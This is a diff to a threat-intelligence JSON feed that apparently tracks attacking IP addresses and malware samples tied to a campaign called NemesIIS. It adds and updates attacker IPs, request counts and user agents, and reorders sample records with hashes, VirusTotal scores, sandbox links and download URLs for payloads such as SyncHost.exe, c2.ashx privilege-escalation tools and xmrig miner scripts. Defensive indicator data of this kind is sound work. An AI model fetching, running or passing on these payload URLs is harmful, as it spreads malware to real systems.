+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko"
       ],
       "source": "observed"
     },
@@ -158984,6 +159155,17 @@
       "source": "observed"
     },
     {
+      "ip": "213.14.10.180",
+      "first_seen": "2027-01-02",
+      "last_seen": "2027-01-02",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "213.140.143.71",
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
@@ -159000,6 +159182,17 @@
       "last_seen": "2026-12-31",
       "requests": 11,
       "kind": "exploit",
+      "source": "observed"
+    },
+    {
+      "ip": "213.191.218.33",
+      "first_seen": "2027-01-02",
+      "last_seen": "2027-01-02",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko"
+      ],
       "source": "observed"
     },
     {
@@ -159788,7 +159981,7 @@
       "ip": "37.186.202.62",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 4,
+      "requests": 5,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -159804,6 +159997,17 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "37.221.240.32",
+      "first_seen": "2027-01-02",
+      "last_seen": "2027-01-02",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -159855,7 +160059,7 @@
       "ip": "38.180.132.25",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 43,
+      "requests": 46,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -159897,9 +160101,10 @@
       "ip": "38.247.132.86",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 1,
+      "requests": 2,
       "kind": "exploit",
       "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko",
         "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
       ],
       "source": "observed"
@@ -159923,6 +160128,17 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "38.43.150.34",
+      "first_seen": "2027-01-02",
+      "last_seen": "2027-01-02",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -160041,7 +160257,7 @@
       "ip": "40.69.86.192",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 58,
+      "requests": 60,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -160881,8 +161097,8 @@
     {
       "ip": "46.19.143.117",
       "first_seen": "2026-12-21",
-      "last_seen": "2026-12-31",
-      "requests": 4234,
+      "last_seen": "2027-01-02",
+      "requests": 4252,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
@@ -161053,6 +161269,17 @@
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "46.232.230.30",
+      "first_seen": "2027-01-02",
+      "last_seen": "2027-01-02",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -161305,11 +161532,12 @@
       "ip": "5.44.252.92",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 3,
+      "requests": 5,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
-        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko"
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko",
+        "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -161353,10 +161581,12 @@
       "ip": "50.229.176.66",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 32,
+      "requests": 67,
       "kind": "exploit",
       "user_agents": [
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko",
+        "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -161434,6 +161664,18 @@
       "source": "observed"
     },
     {
+      "ip": "51.75.196.39",
+      "first_seen": "2027-01-02",
+      "last_seen": "2027-01-02",
+      "requests": 2,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "51.75.69.234",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
@@ -161449,9 +161691,10 @@
       "ip": "51.77.30.181",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 1,
+      "requests": 2,
       "kind": "exploit",
       "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko",
         "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
       ],
       "source": "observed"
@@ -161590,7 +161833,7 @@
       "ip": "52.163.84.99",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 30,
+      "requests": 56,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -161735,7 +161978,7 @@
       "ip": "58.151.88.135",
       "first_seen": "2026-12-14",
       "last_seen": "2027-01-02",
-      "requests": 3353,
+      "requests": 3409,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -161898,7 +162141,7 @@
       "ip": "62.164.222.6",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 59,
+      "requests": 66,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -162158,7 +162401,7 @@
       "ip": "65.79.202.69",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 1,
+      "requests": 2,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
@@ -162195,6 +162438,17 @@
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "67.222.140.110",
+      "first_seen": "2027-01-02",
+      "last_seen": "2027-01-02",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko"
       ],
       "source": "observed"
     },
@@ -162323,9 +162577,10 @@
       "ip": "73.238.34.72",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 3,
+      "requests": 5,
       "kind": "exploit",
       "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
         "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko",
         "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
       ],
@@ -162887,7 +163142,7 @@
       "ip": "81.173.12.26",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 39,
+      "requests": 41,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -162962,7 +163217,7 @@
       "ip": "82.129.92.50",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 48,
+      "requests": 52,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -163038,7 +163293,7 @@
       "ip": "83.240.244.42",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 1,
+      "requests": 2,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko"
@@ -163217,7 +163472,7 @@
       "ip": "85.15.152.12",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 2,
+      "requests": 3,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko",
@@ -163240,7 +163495,7 @@
       "ip": "85.155.15.134",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 16,
+      "requests": 17,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -163251,7 +163506,7 @@
       "ip": "85.155.15.137",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 9,
+      "requests": 10,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
@@ -163881,6 +164136,17 @@
       "source": "observed"
     },
     {
+      "ip": "91.255.4.40",
+      "first_seen": "2027-01-02",
+      "last_seen": "2027-01-02",
+      "requests": 1,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "91.3.166.174",
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-30",
@@ -163998,10 +164264,11 @@
       "ip": "92.154.68.150",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 20,
+      "requests": 26,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko",
         "Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/49.0 Safari/537.36"
       ],
       "source": "observed"
@@ -164217,7 +164484,7 @@
       "ip": "95.133.167.233",
       "first_seen": "2026-12-22",
       "last_seen": "2027-01-02",
-      "requests": 439,
+      "requests": 555,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -164261,7 +164528,7 @@
       "ip": "95.214.181.8",
       "first_seen": "2026-12-24",
       "last_seen": "2027-01-02",
-      "requests": 404046,
+      "requests": 406127,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -164305,7 +164572,7 @@
       "ip": "96.39.61.147",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 15,
+      "requests": 22,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -164369,7 +164636,7 @@
       "ip": "98.175.6.34",
       "first_seen": "2027-01-02",
       "last_seen": "2027-01-02",
-      "requests": 23,
+      "requests": 35,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -165120,34 +165387,10 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "23bd850cc9ae9e5e144ac90b33faefc480a9cce40e1be00a2ff5a77ec15f8f0f",
+      "sha256": "2faf9fcebe514a859d3c5e55523b94349072013c7a79024f492b80503adfe30d",
       "file_name": "2j1b6qd728pxcp8h.ps1",
       "type": "script",
-      "size": 60400,
-      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "fadbbfb19f6c015e76220ae8eb159a3393bd9f4f429b5eed19f68bb97cc0f924",
-      "file_name": "2j1b6qd728pxcp8h.ps1",
-      "type": "script",
-      "size": 98312,
-      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "522c69fdfb94c59c08792cca3bedccbcdc151d07f14ea2554c4bd18e150bd9c8",
-      "file_name": "2j1b6qd728pxcp8h.ps1",
-      "type": "script",
-      "size": 95978,
-      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "cfad74a43ace470bac5d17bbed033d5c480fbd5e80f47db59f23fff2604f3d4b",
-      "file_name": "2j1b6qd728pxcp8h.ps1",
-      "type": "script",
-      "size": 19810,
+      "size": 96393,
       "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
       "delivered_by": "NemesIIS"
     },
@@ -165160,10 +165403,34 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "2faf9fcebe514a859d3c5e55523b94349072013c7a79024f492b80503adfe30d",
+      "sha256": "522c69fdfb94c59c08792cca3bedccbcdc151d07f14ea2554c4bd18e150bd9c8",
       "file_name": "2j1b6qd728pxcp8h.ps1",
       "type": "script",
-      "size": 96393,
+      "size": 95978,
+      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "fadbbfb19f6c015e76220ae8eb159a3393bd9f4f429b5eed19f68bb97cc0f924",
+      "file_name": "2j1b6qd728pxcp8h.ps1",
+      "type": "script",
+      "size": 98312,
+      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "23bd850cc9ae9e5e144ac90b33faefc480a9cce40e1be00a2ff5a77ec15f8f0f",
+      "file_name": "2j1b6qd728pxcp8h.ps1",
+      "type": "script",
+      "size": 60400,
+      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "cfad74a43ace470bac5d17bbed033d5c480fbd5e80f47db59f23fff2604f3d4b",
+      "file_name": "2j1b6qd728pxcp8h.ps1",
+      "type": "script",
+      "size": 19810,
       "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
       "delivered_by": "NemesIIS"
     },
@@ -167326,13 +167593,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "2aa624de7bd0173b0bd1da65900b8582865163b276edf9ca5955f5f4e4c8d9b8",
-      "file_name": "SigmaPotato.exe",
-      "type": "executable",
-      "size": 4500,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "ec68a6bf7f104a815bd21e27e73a8dfb8afcb282d4997bebe9eccd6c89259506",
       "file_name": "SigmaPotato.exe",
       "type": "executable",
@@ -167343,37 +167603,17 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "76c0a4e3a5cac24bf5a7aed938f2e918f324a0c20bd2e77dc1d1119eb2a7c75c",
-      "file_name": "SweetPotato.exe",
+      "sha256": "2aa624de7bd0173b0bd1da65900b8582865163b276edf9ca5955f5f4e4c8d9b8",
+      "file_name": "SigmaPotato.exe",
       "type": "executable",
       "size": 4500,
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "49ebde365694456a28c7d15611a24cafa284637d45c34b4b61d0aee1f333364f",
-      "file_name": "SyncHost.exe",
+      "sha256": "76c0a4e3a5cac24bf5a7aed938f2e918f324a0c20bd2e77dc1d1119eb2a7c75c",
+      "file_name": "SweetPotato.exe",
       "type": "executable",
-      "size": 523808,
-      "url": "http://103.151.53.149/images/SyncHost.exe",
-      "virustotal": "45/64",
-      "sandbox_report": "https://tria.ge/261217-rk6vnsgz6w",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "be22f244ef32809f3a8e214b7e3944b5c4b4d6c6dafe510f4eeb53d6b26aa5c1",
-      "file_name": "SyncHost.exe",
-      "type": "executable",
-      "size": 481792,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "487fb9113d11a7fb17c9c44373ffa338536c4a8a414788525466f8933454bada",
-      "file_name": "SyncHost.exe",
-      "type": "executable",
-      "size": 587808,
-      "url": "http://ffokikll.cliudbet.com/sys/SyncHost.exe",
-      "virustotal": "46/65",
-      "sandbox_report": "https://tria.ge/261226-w6ka1sh13v",
+      "size": 4500,
       "delivered_by": "NemesIIS"
     },
     {
@@ -167387,13 +167627,27 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "8dc3bbd143267f013c8355e8cc2cb15d208056d855d0b65ad59d954795eb31f0",
+      "sha256": "e585c7d2570fb157884926d94a7a58f59036e97fe6d0fb71265826d849614d4f",
+      "file_name": "SyncHost.exe",
+      "type": "binary",
+      "size": 538112,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "487fb9113d11a7fb17c9c44373ffa338536c4a8a414788525466f8933454bada",
       "file_name": "SyncHost.exe",
       "type": "executable",
-      "size": 622112,
-      "url": "http://my.robifirex.com/sys/SyncHost.exe",
-      "virustotal": "45/70",
-      "sandbox_report": "https://tria.ge/261229-n2qcga1v5j",
+      "size": 587808,
+      "url": "http://ffokikll.cliudbet.com/sys/SyncHost.exe",
+      "virustotal": "46/65",
+      "sandbox_report": "https://tria.ge/261226-w6ka1sh13v",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "be22f244ef32809f3a8e214b7e3944b5c4b4d6c6dafe510f4eeb53d6b26aa5c1",
+      "file_name": "SyncHost.exe",
+      "type": "executable",
+      "size": 481792,
       "delivered_by": "NemesIIS"
     },
     {
@@ -167404,20 +167658,13 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "a00f56f59e9cce16cbb2b1693f55286333cfa9e20ff76a41adddc0cfcf32748e",
+      "sha256": "8dc3bbd143267f013c8355e8cc2cb15d208056d855d0b65ad59d954795eb31f0",
       "file_name": "SyncHost.exe",
       "type": "executable",
-      "size": 523808,
-      "url": "https://nrastar.com/sys/SyncHost.exe",
-      "virustotal": "29/64",
-      "sandbox_report": "https://tria.ge/261217-rkljqsbt3m",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "e585c7d2570fb157884926d94a7a58f59036e97fe6d0fb71265826d849614d4f",
-      "file_name": "SyncHost.exe",
-      "type": "binary",
-      "size": 538112,
+      "size": 622112,
+      "url": "http://my.robifirex.com/sys/SyncHost.exe",
+      "virustotal": "45/70",
+      "sandbox_report": "https://tria.ge/261229-n2qcga1v5j",
       "delivered_by": "NemesIIS"
     },
     {
@@ -167425,6 +167672,26 @@
       "file_name": "SyncHost.exe",
       "type": "executable",
       "size": 622862,
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "49ebde365694456a28c7d15611a24cafa284637d45c34b4b61d0aee1f333364f",
+      "file_name": "SyncHost.exe",
+      "type": "executable",
+      "size": 523808,
+      "url": "http://103.151.53.149/images/SyncHost.exe",
+      "virustotal": "45/64",
+      "sandbox_report": "https://tria.ge/261217-rk6vnsgz6w",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "a00f56f59e9cce16cbb2b1693f55286333cfa9e20ff76a41adddc0cfcf32748e",
+      "file_name": "SyncHost.exe",
+      "type": "executable",
+      "size": 523808,
+      "url": "https://nrastar.com/sys/SyncHost.exe",
+      "virustotal": "29/64",
+      "sandbox_report": "https://tria.ge/261217-rkljqsbt3m",
       "delivered_by": "NemesIIS"
     },
     {
@@ -168126,35 +168393,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "a52f9aa7cc1e2dc289a04ccca8101614f4eaab279887c1d0fc8bfd078215103b",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 25996800,
-      "virustotal": "1/69",
-      "sandbox_report": "https://tria.ge/261216-f2rxasst7k",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "4b9d1eb44a3f35121f29b0c16f7a8e9bf93432227b4d731d85cd0b68789aba99",
-      "file_name": "c2.ashx",
-      "type": "script",
-      "size": 317664,
-      "virustotal": "8/46",
-      "sandbox_report": "https://tria.ge/261216-yrrgwsch62",
-      "family": "godpotato",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 347648,
-      "virustotal": "57/69",
-      "sandbox_report": "https://tria.ge/261215-a8khxaew2p",
-      "family": "juicypotato",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "4a9a55ad0ab9e5332fda9a28f118039b7379a778408b69d57281d2f08ccdab6a",
       "file_name": "c2.ashx",
       "type": "script",
@@ -168164,13 +168402,12 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "2039e37c0f06591c67496482050983c19ca62b7004c17df45b7bb0e87825532f",
+      "sha256": "8524fbc0d73e711e69d60c64f1f1b7bef35c986705880643dd4d5e17779e586d",
       "file_name": "c2.ashx",
-      "type": "script",
-      "size": 312541,
-      "virustotal": "9/60",
-      "sandbox_report": "https://tria.ge/261216-ft8j3sec75",
-      "family": "godpotato",
+      "type": "executable",
+      "size": 27136,
+      "virustotal": "43/52",
+      "sandbox_report": "https://tria.ge/261216-psttzagw8q",
       "delivered_by": "NemesIIS"
     },
     {
@@ -168194,6 +168431,45 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "2039e37c0f06591c67496482050983c19ca62b7004c17df45b7bb0e87825532f",
+      "file_name": "c2.ashx",
+      "type": "script",
+      "size": 312541,
+      "virustotal": "9/60",
+      "sandbox_report": "https://tria.ge/261216-ft8j3sec75",
+      "family": "godpotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "4b9d1eb44a3f35121f29b0c16f7a8e9bf93432227b4d731d85cd0b68789aba99",
+      "file_name": "c2.ashx",
+      "type": "script",
+      "size": 317664,
+      "virustotal": "8/46",
+      "sandbox_report": "https://tria.ge/261216-yrrgwsch62",
+      "family": "godpotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036",
+      "file_name": "c2.ashx",
+      "type": "executable",
+      "size": 347648,
+      "virustotal": "57/69",
+      "sandbox_report": "https://tria.ge/261215-a8khxaew2p",
+      "family": "juicypotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "a52f9aa7cc1e2dc289a04ccca8101614f4eaab279887c1d0fc8bfd078215103b",
+      "file_name": "c2.ashx",
+      "type": "executable",
+      "size": 25996800,
+      "virustotal": "1/69",
+      "sandbox_report": "https://tria.ge/261216-f2rxasst7k",
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "6f4f45f27c0b876f47d788f432bf56fd484c60dd0b43f5d6bb7dce5483aa42de",
       "file_name": "c2.ashx",
       "type": "script",
@@ -168201,15 +168477,6 @@
       "virustotal": "8/58",
       "sandbox_report": "https://tria.ge/261216-yrqklach58",
       "family": "godpotato",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "8524fbc0d73e711e69d60c64f1f1b7bef35c986705880643dd4d5e17779e586d",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 27136,
-      "virustotal": "43/52",
-      "sandbox_report": "https://tria.ge/261216-psttzagw8q",
       "delivered_by": "NemesIIS"
     },
     {
@@ -169699,13 +169966,13 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "90e64fc8a60b9e4aefaf6debbcca28047bc7d438ca960780b8f19536849dbea3",
+      "sha256": "091ec302ab55a9aec4a55f732062c5cb76aefd554f49c181112c7fb4b600a9eb",
       "file_name": "h.ps1.decoded",
       "type": "script",
       "size": 42143,
-      "url": "http://103.89.58.210:80/a284149d4.aspx",
+      "url": "http://107.1.223.157:80/a51a96149.aspx",
       "virustotal": "3/61",
-      "sandbox_report": "https://tria.ge/261214-m18xra1t6j",
+      "sandbox_report": "https://tria.ge/261214-m18a8a1t5p",
       "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
@@ -169720,13 +169987,25 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "e4a78c3d02b9587777e805458c3118bcc4f2d1fe5769369b88b18d9e1a0a8611",
+      "sha256": "3d3c6c4638558c6319d4ab9a5795cf47638cdf803f82051f02979510dcf54240",
       "file_name": "h.ps1.decoded",
       "type": "script",
-      "size": 37570,
-      "url": "http://108.181.168.179:80/a714b060f.aspx",
+      "size": 43147,
+      "url": "http://107.1.223.157:80/a51a96149.aspx",
       "virustotal": "4/61",
-      "sandbox_report": "https://tria.ge/261214-ahql8sbz3q",
+      "sandbox_report": "https://tria.ge/261214-nwptra1x2p",
+      "family": "xmrig",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "90e64fc8a60b9e4aefaf6debbcca28047bc7d438ca960780b8f19536849dbea3",
+      "file_name": "h.ps1.decoded",
+      "type": "script",
+      "size": 42143,
+      "url": "http://103.89.58.210:80/a284149d4.aspx",
+      "virustotal": "3/61",
+      "sandbox_report": "https://tria.ge/261214-m18xra1t6j",
+      "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
     {
@@ -169740,25 +170019,13 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "3d3c6c4638558c6319d4ab9a5795cf47638cdf803f82051f02979510dcf54240",
+      "sha256": "e4a78c3d02b9587777e805458c3118bcc4f2d1fe5769369b88b18d9e1a0a8611",
       "file_name": "h.ps1.decoded",
       "type": "script",
-      "size": 43147,
-      "url": "http://107.1.223.157:80/a51a96149.aspx",
+      "size": 37570,
+      "url": "http://108.181.168.179:80/a714b060f.aspx",
       "virustotal": "4/61",
-      "sandbox_report": "https://tria.ge/261214-nwptra1x2p",
-      "family": "xmrig",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "091ec302ab55a9aec4a55f732062c5cb76aefd554f49c181112c7fb4b600a9eb",
-      "file_name": "h.ps1.decoded",
-      "type": "script",
-      "size": 42143,
-      "url": "http://107.1.223.157:80/a51a96149.aspx",
-      "virustotal": "3/61",
-      "sandbox_report": "https://tria.ge/261214-m18a8a1t5p",
-      "family": "xmrig",
+      "sandbox_report": "https://tria.ge/261214-ahql8sbz3q",
       "delivered_by": "NemesIIS"
     },
     {
@@ -169821,24 +170088,24 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "0def645f2c3aafe6f2e8204af335b2b5543c53c1f61eca3758765b2a91c13f53",
-      "file_name": "i70553_dbg1.ps1",
-      "type": "script",
-      "size": 678,
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "3242bdf3d12e5ef5962ee1ae68a60021ced95c960cd069cd16309bba4e2e8bd2",
-      "file_name": "i70553_dbg1.ps1",
-      "type": "script",
-      "size": 297,
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "b34dd14bd4206ab10caa144895e6931cbd94f1b837a4a64c299af62d55192c3e",
